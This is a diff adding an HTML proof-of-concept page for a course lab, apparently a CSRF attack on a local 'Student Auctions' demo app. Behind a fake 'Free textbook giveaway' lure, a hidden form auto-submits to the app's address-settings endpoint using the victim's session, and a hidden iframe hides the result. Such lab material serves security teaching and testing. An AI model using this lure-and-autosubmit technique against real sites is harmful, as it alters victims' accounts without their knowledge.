@@ -1,0 +1,32 @@
+<!doctype html>
+<!--
+  CSE423 Student Auctions - PoC #4 CSRF (Branch_D, profiles)
+  Lab use only, against the local demo stack with fictional data.
+
+  Served from http://localhost:8081 (attacker origin). When the logged-in
+  victim (maria) opens this page, the hidden form is submitted to
+  http://localhost:5000/settings/address with her session cookie.
+-->
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <title>Free textbook giveaway</title>
+</head>
+<body>
+    <h1>Free textbook giveaway!</h1>
+    <p>Checking your entry…</p>
+
+    <iframe name="sink" title="hidden" style="display:none"></iframe>
+    <form id="csrf" method="POST" action="http://localhost:5000/settings/address" target="sink">
+        <input type="hidden" name="line1" value="CSRF PoC - 1 Attacker Road">
+        <input type="hidden" name="city" value="Attackerville">
+        <input type="hidden" name="postal_code" value="6666">
+    </form>
+
+    <script>
+        document.getElementById("csrf").submit();
+        document.querySelector("p").textContent =
+            "Done. Now open http://localhost:5000/settings and check the address.";
+    </script>
+</body>
+</html>
